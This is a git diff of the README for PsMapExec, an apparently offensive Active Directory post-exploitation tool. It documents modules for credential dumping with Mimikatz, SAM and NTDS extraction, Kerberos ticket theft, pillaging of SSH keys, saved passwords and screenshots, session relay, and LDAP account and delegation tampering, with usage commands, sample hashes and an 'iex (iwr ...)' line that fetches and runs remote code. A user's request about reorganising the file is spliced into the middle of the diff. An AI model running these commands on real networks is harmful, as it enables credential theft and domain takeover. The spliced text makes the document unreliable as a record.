@@ -13,11 +13,12 @@ Many of the modules in PsMapExec will produce a fair bit of output. By default m
 
 &nbsp;
 
-<h2>⚔️ All Modules</h2>
+<h2>⚔️ All Modules (Excluding LDAP)</h2>
 <ul>
   <li><a href="#amnesiac">Amnesiac</a></li>
   <li><a href="#console-history">Console History</a></li>
   <li><a href="#dpapi">DPAPI</a></li>
+  <li><a href="#eventcreds">EventCreds</a></li>
   <li><a href="#ekeys">ekeys</a></li>
   <li><a href="#files">Files</a></li>
   <li><a href="#filezilla">Filezilla</a></li>
@@ -28,15 +29,76 @@ Many of the modules in PsMapExec will produce a fair bit of output. By default m
   <li><a href="#notepad">Notepad</a></li>
   <li><a href="#ntds">NTDS</a></li>
   <li><a href="#ntlm">NTLM</a></li>
+  <li><a href="#rdp">RDP</a></li>  
   <li><a href="#sam">SAM</a></li>
   <li><a href="#sccm">SCCM</a></li>
   <li><a href="#sessionexec">SessionExec</a></li>
   <li><a href="#sessionrelay">SessionRelay</a></li>
+  <li><a href="#snipped">Snipped</a></li>
   <li><a href="#ssh">SSH</a></li>
   <li><a href="#tgtdeleg">TGTdeleg</a></li>
   <li><a href="#vnc">VNC</a></li>
   <li><a href="#wi-fi">Wi-FI</a></li>
   <li><a href="#winscp">WinSCP</a></li>
+</ul>
+
+<h2>📜 LDAP Modules</h2>
+<ul>
+  <li><a href="#account-management">Account Management</a>
+    <ul>
+      <li><a href="#addcomputer">AddComputer</a></li>
+      <li><a href="#removecomputer">RemoveComputer</a></li>
+      <li><a href="#resetpassword">ResetPassword</a></li>
+      <li><a href="#toggleaccount">ToggleAccount</a></li>
+    </ul>
+  </li>
+  <li><a href="#group-management">Group Management</a>
+    <ul>
+      <li><a href="#addtogroup">AddToGroup</a></li>
+      <li><a href="#removefromgroup">RemoveFromGroup</a></li>
+    </ul>
+  </li>
+  <li><a href="#spn-management">SPN Management</a>
+    <ul>
+      <li><a href="#addspn">AddSPN</a></li>
+      <li><a href="#removespn">RemoveSPN</a></li>
+    </ul>
+  </li>
+  <li><a href="#delegation-management">Delegation Management</a>
+    <ul>
+      <li><a href="#addrbcd">AddRBCD</a></li>
+      <li><a href="#constraineddelegation">ConstrainedDelegation</a></li>
+      <li><a href="#removerbcd">RemoveRBCD</a></li>
+      <li><a href="#unconstraineddelegation">UnconstrainedDelegation</a></li>
+    </ul>
+  </li>
+  <li><a href="#information-gathering">Information Gathering</a>
+    <ul>
+      <li><a href="#admincount">AdminCount</a></li>
+      <li><a href="#computersids">ComputerSIDs</a></li>
+      <li><a href="#maq">MAQ</a></li>
+      <li><a href="#userdescriptions">UserDescriptions</a></li>
+      <li><a href="#userlogonrestrictions">UserLogonRestrictions</a></li>
+      <li><a href="#userpasswords">UserPasswords</a></li>
+      <li><a href="#usersids">UserSIDs</a></li>
+    </ul>
+  </li>
+  <li><a href="#privilege-escalation">Privilege Escalation</a>
+    <ul>
+      <li><a href="#elevate">Elevate</a></li>
+    </ul>
+  </li>
+  <li><a href="#credential-extraction">Credential Extraction</a>
+    <ul>
+      <li><a href="#gmsa">GMSA</a></li>
+      <li><a href="#timeroast">TimeRoast</a></li>
+    </ul>
+  </li>
+  <li><a href="#authentication--validation">Authentication & Validation</a>
+    <ul>
+      <li><a href="#whoami">whoami</a></li>
+    </ul>
+  </li>
 </ul>
 
 <h2>🔑 Dump Creds</h2>
@@ -54,10 +116,12 @@ Many of the modules in PsMapExec will produce a fair bit of output. By default m
 <h2>🏴‍☠️ Pillaging</h2>
 <ul>
   <li><a href="#console-history">Console History</a></li>
+  <li><a href="#eventcreds">EventCreds</a></li>
   <li><a href="#files">Files</a></li>
   <li><a href="#filezilla">FileZilla</a></li>
   <li><a href="#mdf">MDF</a></li>
   <li><a href="#notepad">Notepad</a></li>
+  <li><a href="#snipped">Snipped</a></li>  
   <li><a href="#ssh">SSH</a></li>
   <li><a href="#vnc">VNC</a></li>
   <li><a href="#wi-fi">Wi-fi</a></li>
@@ -72,28 +136,13 @@ Many of the modules in PsMapExec will produce a fair bit of output. By default m
   <li><a href="#tgtdeleg">TGTDeleg</a></li>
 </ul>
 
-<h2>📜 LDAP Modules</h2>
-<ul>
-  <li><a href="#ldap--ldaps">LDAP / LDAPS</a></li>
-  <li><a href="#maq">MAQ</a></li>
-  <li><a href="#addcomputer">AddComputer</a></li>
-  <li><a href="#addspn">AddSPN</a></li>
-  <li><a href="#removespn">RemoveSPN</a></li>
-  <li><a href="#addtogroup">AddToGroup</a></li>
-  <li><a href="#removefromgroup">RemoveFromGroup</a></li>
-  <li><a href="#toggleaccount">ToggleAccount</a></li>
-  <li><a href="#resetpassword">ResetPassword</a></li>
-  <li><a href="#removecomputer">RemoveComputer</a></li>
-  <li><a href="#elevate">Elevate</a></li>
-  <li><a href="#addrbcd">AddRBCD</a></li>
-  <li><a href="#removerbcd">RemoveRBCD</a></li>
-  <li><a href="#timeroast">TimeRoast</a></li>
-</ul>
+
 
 
 <h2>❓ Other</h2>
 <ul>
   <li><a href="#amnesiac">Amnesiac</a></li>
+  <li><a href="#rdp">RDP</a></li>   
 </ul>
 
 &nbsp;
@@ -113,14 +162,6 @@ Github: [https://github.com/Leo4j/Amnesiac](https://github.com/Leo4j/Amnesiac)
 
 Documentation: [https://leo4j.gitbook.io/amnesiac/get-started/quick-start](https://leo4j.gitbook.io/amnesiac/get-started/quick-start)
 
-### Supported Methods
-
-* MSSQL
-* SMB
-* SessionHunter
-* WMI
-* WinRM
-
 ### Optional Parameters
 
 | Parameter     | Value       | Description                              |
@@ -132,7 +173,7 @@ Documentation: [https://leo4j.gitbook.io/amnesiac/get-started/quick-start](https
 
 ```powershell
 # Standard execution
-PsMapExec [Method] -targets All -Module Amnesiac
+PsMapExec [Method] -Targets [Targets] -Module Amnesiac
 ```
 
 &nbsp;
@@ -148,14 +189,6 @@ Enumerates for and reads the ConsoleHost\_history.txt file within each accessibl
 
 For each system output is stored in `$pwd\PME\PME\Console History\`
 
-### Supported Methods
-
-* MSSQL
-* SMB
-* SessionHunter
-* WMI
-* WinRM
-
 ### Optional Parameters
 
 | Parameter    | Value | Description                              |
@@ -167,7 +200,7 @@ For each system output is stored in `$pwd\PME\PME\Console History\`
 
 ```powershell
 # Standard execution
-PsMapExec [Method] -targets All -Module ConsoleHistory -ShowOutput
+PsMapExec [Method] -Targets [Targets] -Module ConsoleHistory -ShowOutput
 ```
 > Example Output
 ```
@@ -204,14 +237,6 @@ This module elevates to SYSTEM on the target host and extracts and decrypts mach
 
 For each system output is stored in `$pwd\PME\PME\DPAPI\`
 
-### Supported Methods
-
-* MSSQL
-* SMB
-* SessionHunter
-* WMI
-* WinRM
-
 ### Optional Parameters
 
 | Parameter     | Value | Description                        |
@@ -221,7 +246,7 @@ For each system output is stored in `$pwd\PME\PME\DPAPI\`
 
 ### Usage
 ```powershell
-PsMapExec WMI -targets All -Module DPAPI -ShowOutput
+PsMapExec WMI -Targets [Targets] -Module DPAPI -ShowOutput
 ```
 
 > Example Output
@@ -273,20 +298,69 @@ Folder       : C:\Windows\System32\config\systemprofile\AppData\Local\Microsoft\
 &nbsp;
 
 
+<a name="EventCreds"></a>
+## > EventCreds
+
+Parses Sysmon Event ID 1 and Security Event Log ID 4688 for command line credentials
+
+For each system output is stored in `$pwd\PME\EventCreds\`
+
+### Optional Parameters
+
+| Parameter    | Value | Description |
+|-------------|-------|-------------|
+| -ShowOutput | N/A   | Displays each target's output to the console |
+| -SuccessOnly | N/A  | Display only successful results |
+
+### Usage
+
+```powershell
+# Standard execution
+PsMapExec [Method] -Targets [Targets] -Module EventCreds -ShowOutput
+```
+> Example Output
+```
+PS > PsMapExec wmi -Targets all -Module ekeys -ShowOutput
+
+WMI   10.10.10.6      MSSQL02.security.local        Windows Server 2019 Standard    [+] SUCCESS
+
+TimeCreated       : 05/07/2025 16:46:07
+AccountName       : SECURITY\Moe
+ProcessName       : C:\Windows\System32\net.exe
+ParentProcessName : C:\Windows\System32\cmd.exe
+CommandLine       : net  user testu /add Password123
+
+TimeCreated       : 05/07/2025 16:46:03
+AccountName       : SECURITY\Moe
+ProcessName       : C:\Windows\System32\net.exe
+ParentProcessName : C:\Windows\System32\cmd.exe
+CommandLine       : net  user test /add Password123
+
+TimeCreated       : 04/07/2025 21:23:20
+AccountName       : SECURITY\Moe
+ProcessName       : C:\Windows\System32\wbem\WMIC.exe
+ParentProcessName : C:\Windows\System32\cmd.exe
+CommandLine       : wmic  /node:"TARGETHOST" /user:AdminUser /password:Adm1nP@ss process call create "cmd.exe /c whoami"
+
+TimeCreated       : 04/07/2025 21:22:50
+AccountName       : SECURITY\Moe
+ProcessName       : C:\Windows\System32\sc.exe
+ParentProcessName : C:\Windows\System32\cmd.exe
+CommandLine       : sc.exe  create MyService binPath= "C:\MyApp\app.exe" obj= "DOMAIN\ServiceAcct" password=SvcP@s
+```
+
+
+&nbsp;
+
+&nbsp;
+
+
 <a name="ekeys"></a>
 ## > eKeys
 
 Executes Mimikatz's `sekurlsa::ekeys` on each target system to retrieve Kerberos encryption keys.
 
 For each system output is stored in `$pwd\PME\eKeys\`
-
-### Supported Methods
-
-* MSSQL
-* SMB
-* SessionHunter
-* WMI
-* WinRM
 
 ### Optional Parameters
 
@@ -300,7 +374,7 @@ For each system output is stored in `$pwd\PME\eKeys\`
 
 ```powershell
 # Standard execution
-PsMapExec [Method] -targets All -Module eKeys -ShowOutput
+PsMapExec [Method] -Targets [Targets] -Module eKeys -ShowOutput
 ```
 > Example Output
 ```
@@ -401,14 +475,6 @@ This can be used to help identify interesting files on each system for which may
 
 For each system output is stored in `$pwd\PME\PME\User Files\`
 
-### Supported Methods
-
-* MSSQL
-* SMB
-* SessionHunter
-* WMI
-* WinRM
-
 ### Optional Parameters
 
 | Parameter    | Value | Description |
@@ -420,7 +486,7 @@ For each system output is stored in `$pwd\PME\PME\User Files\`
 
 ```powershell
 # Standard execution
-PsMapExec [Method] -targets All -Module Files -ShowOutput
+PsMapExec [Method] -Targets [Targets] -Module Files -ShowOutput
 ```
 
 >  Example Output
@@ -469,14 +535,6 @@ Any discovered credentials will be decoded to the plaintext value if not encrypt
 
 For each system output is stored in `$pwd\PME\PME\FileZilla\`
 
-### Supported Methods
-
-* MSSQL
-* SMB
-* SessionHunter
-* WMI
-* WinRM
-
 ### Optional Parameters
 
 | Parameter     | Value | Description                        |
@@ -487,7 +545,7 @@ For each system output is stored in `$pwd\PME\PME\FileZilla\`
 ### Usage
 ```powershell
 # Standard execution
-PsMapExec [Method] -targets All -Module FileZilla -ShowOutput
+PsMapExec [Method] -Targets [Targets] -Module FileZilla -ShowOutput
 ```
 
 > Example Output
@@ -527,14 +585,6 @@ Dumps Kerberos tickets on the remote system. The code is based on PowerShell Ker
 
 For each system output is stored in $pwd\PME\Tickets\KerbDump\\
 
-### Supported Methods
-
-* MSSQL
-* SMB
-* SessionHunter
-* WMI
-* WinRM
-
 ### Optional Parameters
 
 | Parameter     | Value              | Description |
@@ -548,10 +598,10 @@ For each system output is stored in $pwd\PME\Tickets\KerbDump\\
 
 ```powershell
 # Standard execution
-PsMapExec [Method] -targets All -Module KerbDump -ShowOutput
+PsMapExec [Method] -Targets [Targets] -Module KerbDump -ShowOutput
 
 # Monitor collection for 15 minutes on remote host
-PsMapExec [Method] -targets All -Module KerbDump -ShowOutput -Option "kerbdump:monitor:15"
+PsMapExec [Method] -Targets [Targets] -Module KerbDump -ShowOutput -Option "kerbdump:monitor:15"
 ```
 
 > Example Output
@@ -667,14 +717,6 @@ Executes Mimikatz's `sekurlsa::logonpasswords` on the target system.
 
 Output for each system is stored in `$pwd\PME\LogonPasswords\`
 
-### Supported Methods
-
-* MSSQL
-* SMB
-* SessionHunter
-* WMI
-* WinRM
-
 ### Optional Parameters
 
 | Parameter     | Value | Description |
@@ -688,7 +730,7 @@ Output for each system is stored in `$pwd\PME\LogonPasswords\`
 
 ```powershell
 # Standard execution
-PsMapExec [Method] -targets All -Module LogonPasswords -ShowOutput
+PsMapExec [Method] -Targets [Targets] -Module LogonPasswords -ShowOutput
 ```
 
 > Example Output
@@ -800,14 +842,6 @@ Executes Mimikatz's `lsadump::secrets` on the target system.
 
 Output for each system is stored in `$pwd\PME\LSA\`
 
-### Supported Methods
-
-* MSSQL
-* SMB
-* SessionHunter
-* WMI
-* WinRM
-
 ### Optional Parameters
 
 | Parameter     | Value | Description                        |
@@ -819,7 +853,7 @@ Output for each system is stored in `$pwd\PME\LSA\`
 
 ```powershell
 # Standard execution
-PsMapExec [Method] -targets All -Module LSA -ShowOutput
+PsMapExec [Method] -Targets [Targets] -Module LSA -ShowOutput
 ```
 
 > Example Output
@@ -881,13 +915,6 @@ This module creates a Volume Shadow Copy of the running MSSQL database, allowing
 Based on [Invoke-MDF](https://github.com/The-Viper-One/Invoke-DumpMDF)  
 Which is based on the original work of [XPN](https://github.com/xpn/Powershell-PostExploitation/blob/master/Invoke-MDFHashes/Get-MDFHashes.ps1)
 
-### Supported Methods
-
-* SMB
-* SessionHunter
-* WMI
-* WinRM
-
 | Parameter    | Value   | Description |
 |-------------|---------|-------------|
 | -ShowOutput | N/A     | Displays each target's output to the console |
@@ -897,7 +924,7 @@ Which is based on the original work of [XPN](https://github.com/xpn/Powershell-P
 
 ```powershell
 # Standard execution
-PsMapExec [Method] -targets All -Module MDF -ShowOutput
+PsMapExec [Method] -Targets [Targets] -Module MDF -ShowOutput
 ```
 > Example Output
 ```
@@ -937,14 +964,6 @@ Default behavior in Windows 11 and Windows Server 2025 is to store Notepad files
 
 For each system output is stored in `$pwd\PME\PME\Notepad\`
 
-### Supported Methods
-
-* MSSQL
-* SMB
-* SessionHunter
-* WMI
-* WinRM
-
 ### Optional Parameters
 
 | Parameter     | Value | Description                        |
@@ -956,7 +975,7 @@ For each system output is stored in `$pwd\PME\PME\Notepad\`
 
 ```powershell
 # Standard execution
-PsMapExec [Method] -targets All -Module Notepad -ShowOutput
+PsMapExec [Method] -Targets [Targets] -Module Notepad -ShowOutput
 ```
 
 ### > Example Output
@@ -1004,14 +1023,6 @@ Output for each system is stored in `$pwd\PME\DCSync\DCSync_Full_Dump`
 
 **Note:** There should be a link here to DCSync method as the outcome is the same.
 
-### Supported Methods
-
-* MSSQL
-* SMB
-* SessionHunter
-* WMI
-* WinRM
-
 ### Optional Parameters
 
 | Parameter     | Value | Description |
@@ -1025,7 +1036,7 @@ Output for each system is stored in `$pwd\PME\DCSync\DCSync_Full_Dump`
 
 ```powershell
 # Standard execution
-PsMapExec [Method] -targets "DC02.Security.local" -Module NTDS -ShowOutput
+PsMapExec [Method] -Targets [Targets] -Module NTDS -ShowOutput
 ```
 > Example Output
 ```
@@ -1083,6 +1094,53 @@ The goal of parsing is twofold:
    - Users where the **password matches the `sAMAccountName`** (enabled only).
    - Enabled users **sharing identical passwords** (password reuse across accounts).
 
+
+&nbsp;
+
+&nbsp;
+
+
+<a name="rdp"></a>
+## > RDP
+
+Enable or Disable RDP on the remote system
+
+### Optional Parameters
+
+| Parameter    | Value | Description                                 |
+| ------------ | ----- | ------------------------------------------- |
+| -ShowOutput  | N/A   | Displays each targets output to the console |
+| -SuccessOnly | N/A   | Display only successful results             |
+| -Option | rdp:enable   | Enables RDP on the remote system            |
+| -Option | rdp:disable  | Disables RDP on the remote system            |
+
+### Usage
+
+```powershell
+# Enable RDP on remote systems
+PsMapExec [Method] -Targets [Targets] -Module RDP -Option "RDP:Enable"
+
+# Disable RDP on remote systems
+PsMapExec [Method] -Targets [Targets] -Module RDP -Option "RDP:Disable"
+```
+> Example Output
+```
+PS > PsMapExec wmi -Targets all -module rdp -Option rdp:disable
+
+WMI   192.168.56.10   KINGSLANDING   SEVENKINGDOMS.LOCAL         Windows Server 2019 Datacenter Evaluation   [+] SUCCESS
+The operation completed successfully.
+
+WMI   192.168.56.21   THE-EYRIE      SEVENKINGDOMS.LOCAL         Windows Server 2019 Datacenter Evaluation   [+] SUCCESS
+The operation completed successfully.
+```
+
+
+
+&nbsp;
+
+&nbsp;
+
+
 <a name="ntlm"></a>
 ## > NTLM
 
@@ -1108,13 +1166,6 @@ C:\Users\SRV2019-Admin>quser
 
 Output for  NTLM is stored `$PWD\PME\NTLM\`
 
-### Supported Methods
-
-* SMB
-* SessionHunter
-* WMI
-* WinRM
-
 ### Optional Parameters
 
 | Parameter    | Value | Description                                 |
@@ -1125,14 +1176,7 @@ Output for  NTLM is stored `$PWD\PME\NTLM\`
 ### Usage
 
 ```powershell
-# SMB execution with password authentication, targeting workstations
-PsMapExec SMB -Module SessionExec -Targets "Workstations" -Username [User] -Password [Pass] -Command "whoami /all"
-
-# WinRM execution with hash authentication, targeting servers
-PsMapExec WinRM -Module SessionExec -Targets "Servers" -Username [User] -Hash [Hash] -Command "whoami /all"
-
-# WMI execution with Kerberos ticket authentication (Username not required)
-PsMapExec WMI -Module SessionExec -Targets "All" -Ticket [doI..] 
+PsMapExec [Method] -Targets [Targets] -Module ntlm -ShowOutput
 ```
 
 > Example Output
@@ -1201,14 +1245,6 @@ Dumps SAM credentials for each target system using a heavily modified version of
 
 For each system output is stored in $pwd\PME\PME\SAM\\
 
-### Supported Methods
-
-* MSSQL
-* SMB
-* SessionHunter
-* WMI
-* WinRM
-
 ### Optional Parameters
 
 | Parameter     | Value | Description |
@@ -1221,7 +1257,7 @@ For each system output is stored in $pwd\PME\PME\SAM\\
 ### Usage
 ```powershell
 # Standard execution
-PsMapExec [Method] -targets All -Module SAM -ShowOutput
+PsMapExec [Method] -Targets [Targets] -Module SAM -ShowOutput
 ```
 
 > Example Output
@@ -1285,13 +1321,6 @@ Administrator:aad3b435b51404eeaad3b435b51404ee:2b576acbe6bcfda7294d6bd18041b8fe:
 
 Dumps local SCCM secrets for Network Access Account credentials and Task sequence data. Collected information is automatically parsed and organized where it will be stored in `$PWD\PME\SCCM\`.
 
-### Supported Methods
-
-* SMB
-* SessionHunter
-* WMI
-* WinRM
-
 ### Optional Parameters
 
 | Parameter     | Value | Description |
@@ -1303,14 +1332,7 @@ Dumps local SCCM secrets for Network Access Account credentials and Task sequenc
 ### Usage
 
 ```powershell
-# SMB execution with password authentication, targeting workstations
-PsMapExec SMB -Targets "Workstations" -Username [User] -Password [Pass] -Module SCCM
-
-# WinRM execution with hash authentication, targeting servers
-PsMapExec WinRM -Targets "Servers" -Username [User] -Hash [Hash] -Module SCCM
-
-# WMI execution with Kerberos ticket authentication (Username not required)
-PsMapExec WMI -Targets "All" -Ticket [doI..] -Module SCCM
+PsMapExec [Method] -Targets [Targets] -Module sccm -ShowOutput
 ```
 > Example Output
 ```
@@ -1460,13 +1482,6 @@ C:\Users\SRV2019-Admin>quser
 
 Output for  SessionExec is stored `$PWD\PME\SCCM\`.
 
-### Supported Methods
-
-* SMB
-* SessionHunter
-* WMI
-* WinRM
-
 ### Optional Parameters
 
 | Parameter    | Value   | Description |
@@ -1479,14 +1494,7 @@ Output for  SessionExec is stored `$PWD\PME\SCCM\`.
 
 
 ```powershell
-# SMB execution with password authentication, targeting workstations
-PsMapExec SMB -Module SessionExec -Targets "Workstations" -Username [User] -Password [Pass] -Command "whoami /all"
-
-# WinRM execution with hash authentication, targeting servers
-PsMapExec WinRM -Module SessionExec -Targets "Servers" -Username [User] -Hash [Hash] -Command "whoami /all"
-
-# WMI execution with Kerberos ticket authentication (Username not required)
-PsMapExec WMI -Module SessionExec -Targets "All" -Ticket [doI..] 
+PsMapExec [Method] -Targets [Targets] -Module SessionExec -ShowOutput
 ```
 
 > Example Output
@@ -1531,13 +1539,6 @@ C:\Users\Administrator.SECURITY> quser
  administrator         console             3  Active      none   21/05/2025 17:50
 ```
 
-### Supported Methods
-
-* SMB
-* SessionHunter
-* WMI
-* WinRM
-
 ### Optional Parameters
 
 | Parameter     | Value | Description                        |
@@ -1557,7 +1558,7 @@ iex (iwr -UseBasicParsing https://raw.githubusercontent.com/Kevin-Robertson/Inve
 Invoke-Inveigh -ConsoleOutput Y -NBNS Y -mDNS Y -HTTPS Y -Proxy Y -IP 10.10.10.11
 
 # Run PsMapExec, ensuring -ListenerIP is set to the same IP address as above.
-PsMapExec wmi -Targets all -Module sessionrelay -ListenerIP 10.10.10.11
+PsMapExec [Method] -Targets [Targets] -Module SessionRelay -ListenerIP 10.10.10.11
 ```
 
 > Example Output (PsMapExec)
@@ -1593,17 +1594,37 @@ Administrator::SECURITY:089FF062A0ED001D:B6CEC6BD38A070CC23C2B3027F6A197A:010100
 
 &nbsp;
 
+
+
+<a name="snipped"></a>
+## > Snipped
+
+Connects to the remote system and looks for screenshots taken using the snipping tool in each users pictures directory. Each image is then downloaded and transferred back to PsMapExec for review. Obtained images will be stored in `$PWD\PME\Snipped\`
+
+### Optional Parameters
+
+|              |     |                                             |
+| ------------ | --- | ------------------------------------------- |
+| -ShowOutput  | N/A | Displays each targets output to the console |
+| -SuccessOnly | N/A | Display only successful results             |
+
+### Usage Examples
+
+```powershell
+PsMapExec [Method] -Targets [Targets] -Module Snipped
+```
+
+
+&nbsp;
+
+&nbsp;
+
+
+
 <a name="ssh"></a>
 ## > SSH
 
 Connects to the remote system and looks for SSH keys and known hosts within each user folder within `.ssh` Collected information is automatically parsed and organized where it will be stored in `$PWD\PME\SSH\`
-
-### Supported Methods
-
-* SMB
-* SessionHunter
-* WMI
-* WinRM
 
 ### Optional Parameters
 
@@ -1616,14 +1637,7 @@ Connects to the remote system and looks for SSH keys and known hosts within each
 ### Usage Examples
 
 ```powershell
-# SMB execution with password authentication, targeting workstations
-PsMapExec SMB -Targets "Workstations" -Username [User] -Password [Pass] -Module SSH
-
-# WinRM execution with hash authentication, targeting servers
-PsMapExec WinRM -Targets "Servers" -Username [User] -Hash [RC4/AES256/NTLM] -Module SSH
-
-# WMI execution with Kerberos ticket authentication (Username not required)
-PsMapExec WMI -Targets "All" -Ticket [doI..] -Module SSH
+PsMapExec [Method] -Targets [Targets] -Module SSH -ShowOutput
 ```
 
 > Example Output
@@ -1692,7 +1706,7 @@ Output for  TGTDeleg is stored `$PWD\PME\TGTDeleg\`.
 
 ```powershell
 # Standard execution
-PsMapExec [Method] -targets All -Module TGTDeleg
+PsMapExec [Method] -Targets [Targets] -Module TGTDeleg
 ```
 
 > Example Output
@@ -1755,14 +1769,6 @@ This module  searches for VNC passwords stored in the registry and configuration
 
 For each system output is stored in `$pwd\PME\PME\VNC\`
 
-### Supported Methods
-
-* MSSQL
-* SMB
-* SessionHunter
-* WMI
-* WinRM
-
 ### Optional Parameters
 
 | Parameter     | Value | Description                        |
@@ -1774,7 +1780,7 @@ For each system output is stored in `$pwd\PME\PME\VNC\`
 
 ```powershell
 # Standard execution
-PsMapExec [Method] -targets All -Module VNC -ShowOutput
+PsMapExec [Method] -Targets [Targets] -Module VNC -ShowOutput
 ```
 
 > Example Output
@@ -1816,14 +1822,6 @@ Identifies Wi-Fi connection credentials on the target
 
 For each system output is stored in `$pwd\PME\PME\Wi-Fi\`
 
-### Supported Methods
-
-* MSSQL
-* SMB
-* SessionHunter
-* WMI
-* WinRM
-
 ### Optional Parameters
 
 | Parameter     | Value | Description                        |
@@ -1835,7 +1833,7 @@ For each system output is stored in `$pwd\PME\PME\Wi-Fi\`
 
 ```powershell
 # Standard execution
-PsMapExec [Method] -targets All -Module WiFi -ShowOutput
+PsMapExec [Method] -Targets [Targets] -Module WiFi -ShowOutput
 ```
 
 > Example Output
@@ -1864,14 +1862,6 @@ This module iterates through  the registry and identifies WinSCP session informa
 
 For each system output is stored in `$pwd\PME\PME\WinSCP\`
 
-### Supported Methods
-
-* MSSQL
-* SMB
-* SessionHunter
-* WMI
-* WinRM
-
 ### Optional Parameters
 
 | Parameter     | Value | Description                        |
@@ -1883,7 +1873,7 @@ For each system output is stored in `$pwd\PME\PME\WinSCP\`
 
 ```powershell
 # Standard execution
-PsMapExec [Method] -targets All -Module WinSCP -ShowOutput
+PsMapExec [Method] -Targets [Targets] -Module WinSCP -ShowOutput
 ```
 
 > Example Output
@@ -1910,36 +1900,28 @@ MSSQL02\protected scp_user@secure.local secure.local scp_user Passw0rd111
 
 &nbsp;
 
+I got this markdown file. I have tried to list the module headers alphabetically, but could really do with grouping these modules together by category then alphabeitcally within.
+
+For example, AddSPN and RemoveSPN and ToggleAccount would be under "User Modification"
+
 <a name="ldap--ldaps"></a>
 ## > LDAP / LDAPS
 
 The following modules below are all exclusive to the LDAP or LDAPS method within PsMapExec.
 
 ```powershell
-PsMapExec LDAP -Targets DC01.security.local -Module "<ModuleName>"
-PsMapExec LDAPS -Targets DC01.security.local -Module "<ModuleName>"
+PsMapExec LDAP -Targets [Targets] -Module [Module]
+PsMapExec LDAPS -Targets [Targets] -Module [Module]
 ```
 
-### MAQ
+## Account Management
 
-Gets the domain Machine Account Quota value.
-
-```powershell
-PsMapExec ldap -Targets DC01 -Username Arbiter -Password "Password123!"  -Module MAQ
-```
-```
-PS > PsMapExec ldap -Targets DC01.Security.local -Module maq
-
-LDAP   10.10.10.100    DC01.security.local   Windows Server 2022 Standard   [+] SUCCESS
-
-Machine Account Quota: 10
-```
 ### AddComputer
 
 Adds a new computer account to the domain
 
 ```powershell
-PsMapExec ldap -Targets DC01 -Module addcomputer
+PsMapExec LDAP -Targets [Targets] -domain [Domain] -Module AddComputer
 ```
 ```
 PS > PsMapExec ldap -Targets DC01 -Module addcomputer
@@ -1953,63 +1935,34 @@ LDAP   10.10.10.100    DC01.security.local   Windows Server 2022 Standard   [+] 
 [*] DN       : CN=Evil_yJbI,CN=Computers,DC=security,DC=local
 ```
 
-### AddSPN
+### RemoveComputer
 
-Adds a new random SPN to the target account
+Removes the specified computer account from the domain
 
 ```powershell
-PsMapExec ldap -Targets DC01 -Module AddSPN -TargetDN "CN=Moe,CN=Users,DC=SECURITY,DC=LOCAL"
+PsMapExec LDAP -Targets [Targets] -domain [Domain] -TargetDN [TargetDN] -Module RemoveComputer
 ```
 ```
-PS > PsMapExec ldap -Targets DC01 -Module AddSPN -TargetDN "CN=Moe,CN=Users,DC=SECURITY,DC=LOCAL"
+PS > PsMapExec ldap -Targets DC01 -Module RemoveComputer -TargetDN "CN=Evil_fsBk,CN=Computers,DC=security,DC=local"
 
 LDAP   10.10.10.100    DC01.security.local   Windows Server 2022 Standard   [+] SUCCESS
 
-[*] Successfully set SPN "cifs/J30ZiozDkMQL4qbd.domain.com" for CN=Moe,CN=Users,DC=SECURITY,DC=LOCAL
+[*] Successfully removed "CN=Evil_fsBk,CN=Computers,DC=security,DC=local" from the domain.
 ```
-### RemoveSPN
 
-Removes **ALL** SPNs from the target account
+### ResetPassword
+
+Resets the password of the account to a random value
 
 ```powershell
-PsMapExec ldap -Targets DC01 -Module RemoveSPN -TargetDN "CN=Moe,CN=Users,DC=SECURITY,DC=LOCAL"
+PsMapExec LDAP -Targets [Targets] -domain [Domain] -TargetDN [TargetDN] -Module ResetPassword
 ```
 ```
-PS > PsMapExec ldap -Targets DC01 -Module RemoveSPN -TargetDN "CN=Moe,CN=Users,DC=SECURITY,DC=LOCAL"
+PS > PsMapExec ldap -Targets DC01 -Module ResetPassword -TargetDN "CN=Moe,CN=Users,DC=SECURITY,DC=LOCAL"
 
 LDAP   10.10.10.100    DC01.security.local   Windows Server 2022 Standard   [+] SUCCESS
 
-[*] Successfully Unset SPNs for CN=Moe,CN=Users,DC=SECURITY,DC=LOCAL
-```
-
-### AddToGroup
-
-Adds a specified object to a group
-
-```powershell
-PsMapExec ldap -Targets DC01 -Username Arbiter -Password "Password123!" -Module AddToGroup -GroupDN "CN=Spicy_Admins,CN=Users,DC=SECURITY,DC=LOCAL" -TargetDN "CN=Moe,CN=Users,DC=SECURITY,DC=LOCAL"
-```
-```
-PS > PsMapExec ldap -Targets DC01 -Module AddToGroup -GroupDN "CN=Spicy_Admins,CN=Users,DC=SECURITY,DC=LOCAL" -TargetDN "CN=Moe,CN=Users,DC=SECURITY,DC=LOCAL"
-
-LDAP   10.10.10.100    DC01.security.local   Windows Server 2022 Standard   [+] SUCCESS
-
-[*] Successfully added CN=Moe,CN=Users,DC=SECURITY,DC=LOCAL to CN=Spicy_Admins,CN=Users,DC=SECURITY,DC=LOCAL
-```
-
-### RemoveFromGroup
-
-Removes a specified object from a group
-
-```powershell
-PsMapExec ldap -Targets DC01 -Username Arbiter -Password "Password123!" -Module RemoveFromGroup -GroupDN "CN=Spicy_Admins,CN=Users,DC=SECURITY,DC=LOCAL" -TargetDN "CN=Moe,CN=Users,DC=SECURITY,DC=LOCAL"
-```
-```
-PS > PsMapExec ldap -Targets DC01 -Module RemoveFromGroup -GroupDN "CN=Spicy_Admins,CN=Users,DC=SECURITY,DC=LOCAL" -TargetDN "CN=Moe,CN=Users,DC=SECURITY,DC=LOCAL"
-
-LDAP   10.10.10.100    DC01.security.local   Windows Server 2022 Standard   [+] SUCCESS
-
-[*] Successfully removed CN=Moe,CN=Users,DC=SECURITY,DC=LOCAL from CN=Spicy_Admins,CN=Users,DC=SECURITY,DC=LOCAL
+[*] Successfully reset "CN=Moe,CN=Users,DC=SECURITY,DC=LOCAL" password to qupaI4fV1Y3BHeXd
 ```
 
 ### ToggleAccount
@@ -2017,7 +1970,7 @@ LDAP   10.10.10.100    DC01.security.local   Windows Server 2022 Standard   [+] 
 Enables / Disabled the specified user or computer account
 
 ```powershell
-PsMapExec ldap -Targets DC01 -Username Arbiter -Password "Password123!" -Module ToggleAccount -TargetDN "CN=Moe,CN=Users,DC=SECURITY,DC=LOCAL"
+PsMapExec LDAP -Targets [Targets] -domain [Domain] -Module ToggleAccount -TargetDN [TargetDN]
 ```
 ```
 PS > PsMapExec ldap -Targets DC01 -Module ToggleAccount -TargetDN "CN=Moe,CN=Users,DC=SECURITY,DC=LOCAL"
